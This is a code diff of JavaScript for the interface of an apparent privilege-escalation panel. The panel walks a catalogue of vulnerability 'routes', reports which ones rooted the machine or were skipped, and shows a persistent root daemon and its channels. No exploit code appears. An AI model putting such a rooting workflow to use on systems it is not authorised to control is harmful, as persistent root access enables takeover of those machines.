+  const badge=off?'Not set':(!compared?'Never checked':(!avail?'Up to date':(newer?'Differs · larger':'Differs · not larger')));
   const heroIco=off?'<path d="M12 9v4"/><path d="M12 17h.01"/><circle cx="12" cy="12" r="9"/>':'<path d="M12 3v10.5"/><path d="m7.2 9.2 4.8 4.8 4.8-4.8"/><path d="M4 20.5h16"/>';
   let h='<div class="upd-wrap">';
   h+='<div class="upd-hero '+heroCls+'"><div class="upd-hero-icon '+(off?'is-off':'')+'"><svg viewBox="0 0 24 24">'+heroIco+'</svg></div>'
@@ -58393,7 +59878,9 @@ function rootRender(){
     m.innerHTML=html;
   }
   const cnt=document.getElementById('rootCount');
-  if(cnt)cnt.textContent='- '+(d.vulns||[]).length+' entries';
+  if(cnt)cnt.textContent='- '+(d.vulns||[]).length+' methods';
+  CATALOG_CACHE=(d.vulns||[]);
+  if(typeof rrTally==='function')rrTally(RR_STATE,CATALOG_CACHE);
   const sum=document.getElementById('rootSum');
   if(sum){
     const reach=(d.vulns||[]).filter(x=>x.status==='vulnerable'||x.status==='check').map(x=>x.name);
@@ -58428,6 +59915,22 @@ function rootRender(){
   ['rootPass','rootPassQuick'].forEach(id=>{const pass=document.getElementById(id);
     if(pass)pass.style.display=((typeof RK!=='undefined'&&RK.wantPass)||!sy.sudo)?'block':'none';});
   if(typeof rkFacts==='function')rkFacts();
+}
+/* The routes the clock stopped, named one by one. They used to exist only as a
+   number in the answer and as a single cut-off sentence in the step list, which
+   meant a reader was told "86 were not walked" and never which ones. A route
+   that was not walked is not a route that failed - it gets its own block, its
+   own words, and its own place to be asked about by name. */
+function rootSkipped(r){
+  const box=document.getElementById('rootSkipped');if(!box)return;
+  const names=(r&&r.skipped_routes)||[];
+  if(!names.length){box.innerHTML='';box.style.display='none';return;}
+  box.style.display='';
+  const budget=(r&&r.budget_ms)||0;
+  const head='<div class="root-skip-h"><b>'+names.length+'</b> routes were not walked: the '
+    +budget+'ms budget ran out first. They are not failures - nothing was tried against them.</div>';
+  const list=names.map(n=>'<span class="root-skip-one">'+rootEsc(n)+'</span>').join('');
+  box.innerHTML=head+'<div class="root-skip-list">'+list+'</div>';
 }
 function rootSteps(steps){
   const box=document.getElementById('rootSteps');if(!box)return;
@@ -58520,6 +60023,22 @@ function rrTile(c){
     +'<div class="rr-tile-out">'+(r?rootEsc(r.out||(r.ok?'done':'refused')):'')+'</div>'
     +'</div>';
 }
+function rrTally(st, catalogue){
+  const set=function(id,v){const e=document.getElementById(id);if(e)e.textContent=(v===null||v===undefined)?'-':String(v);};
+  /* Both lists are read from the cache when the state has not arrived yet: the
+     tally is drawn on load and again whenever either list lands, and it must not
+     show a dash just because it was asked before its own data did. */
+  const ch=(st&&st.channels)||(typeof CHANNELS_CACHE!=='undefined'&&CHANNELS_CACHE)||[];
+  const rows=(catalogue&&catalogue.length)?catalogue:((typeof CATALOG_CACHE!=='undefined'&&CATALOG_CACHE)||[]);
+  set('rtMethods', rows.length?rows.length:null);
+  set('rtChannels', ch.length?ch.length:null);
+  set('rtOpen', ch.length?ch.filter(c=>c.available).length:null);
+  set('rtSteps', null);
+  /* the walk count is not known until a walk has run - asking for it here would
+     start one, which is exactly what the panel promises not to do on load */
+  if(RR_LAST_WALK){set('rtSteps', (RR_LAST_WALK.steps||[]).length);}
+}
+let RR_LAST_WALK=null;
 function rrMethods(list,installedId,target){
   const box=document.getElementById(target);if(!box)return;
   box.innerHTML=(list||[]).map(m=>{
@@ -58563,6 +60082,7 @@ function rrLog(list,target){
 }
 function rootSnip(t,n){t=(t||'').replace(/\s+/g,' ').trim();return t.length>n?t.slice(0,n)+'…':t;}
 let CHANNELS_CACHE=null;
+let CATALOG_CACHE=null;
 let RR_STATE=null;
 function rootRenderRooted(st){
   const ov=document.getElementById('rootOv');
@@ -58577,6 +60097,7 @@ function rootRenderRooted(st){
   const rk=document.getElementById('rootMain');
   if(rk&&!(typeof RK!=='undefined'&&RK.busy))rk.style.display=inst?'none':'flex';
   if(st&&st.channels)CHANNELS_CACHE=st.channels;
+  if(st&&st.channels&&typeof rrTally==='function')rrTally(st,CATALOG_CACHE);
   if(typeof rkFacts==='function')rkFacts();
   const il=document.getElementById('rootMethodList');
   if(il)rrMethods((st&&st.channels)||CHANNELS_CACHE||[],'', 'rootMethodList');
@@ -58601,7 +60122,7 @@ function rootRenderRooted(st){
     const d=st.daemon||{};
     badges.innerHTML=rrBadge('uid 0',true)
       +rrBadge('root daemon '+(d.alive?('running, pid '+(d.pid||0)):'not running'),!!d.alive)
-      +rrBadge((st.channels||[]).filter(c=>c.available).length+' methods usable here',true)
+      +rrBadge((st.channels||[]).filter(c=>c.available).length+' of '+(st.channels||[]).length+' channels open',true)
       +rrBadge('survives a reboot',true);
   }
   const ctl=document.getElementById('rrCtl');
@@ -58609,8 +60130,11 @@ function rootRenderRooted(st){
   const cc=document.getElementById('rrCtlCount');if(cc)cc.textContent='- '+((st.controls||[]).length)+' capabilities';
   rrLog(st.log||[],'rrLog');
   const lc=document.getElementById('rrLogCount');if(lc)lc.textContent='- '+((st.log||[]).length)+' entries';
+  /* the tally: every number beside its own name, filled from the same two answers
+     the panel just drew, so the four can never drift apart from what is on screen */
+  rrTally(st, CHANNELS_CACHE);
   rrMethods(st.channels||[],st.channel,'rrMethods');
-  const mc=document.getElementById('rrMethodCount');if(mc)mc.textContent='- '+((st.channels||[]).length)+' methods';
+  const mc=document.getElementById('rrMethodCount');if(mc)mc.textContent='- '+((st.channels||[]).length)+' channels';
 }
 async function rrRunCtl(ctl){
   const tile=document.querySelector('.rr-tile[data-tile="'+ctl+'"]');
@@ -58842,7 +60366,7 @@ async function rkRun(){
       await rkSleep(900);
       q=await rootCall('rooted');
     }
-    if(q&&q.rooted&&q.rooted.channels)CHANNELS_CACHE=q.rooted.channels;
+    if(q&&q.rooted&&q.rooted.channels){CHANNELS_CACHE=q.rooted.channels;if(typeof rrTally==='function')rrTally(q.rooted,CATALOG_CACHE);}
     else if(q&&q.rooted&&q.rooted.os_supported===false){
       var osn=String(q.rooted.os||'this system');osn=osn.charAt(0).toUpperCase()+osn.slice(1);
       rkSay('<b>This is '+rootEsc(osn)+'.</b> The rooting catalogue is written for Linux; on this system the manager already acts with the full rights of the account it runs under.','');
@@ -59039,7 +60563,13 @@ document.getElementById('rootGo')?.addEventListener('click',async()=>{
   if(btn)btn.disabled=false;
   if(pass)pass.value='';
   if(!r){rootBanner('The request failed.','bad');return;}
+  /* the walk count only exists once a walk has run, so it is taken from the
+     answer in hand rather than assumed - and the ones the clock stopped are
+     counted separately, because "walked" and "not walked" are not the same */
+  RR_LAST_WALK=r;
+  rrTally(RR_STATE,CATALOG_CACHE);
   rootSteps(r.steps||[]);
+  rootSkipped(r);
   if(r.ok){
     rootAdvice([]);
     rootBanner('Rooted - stopped at: '+r.stopped_at+'. '+(r.message||''),'good');
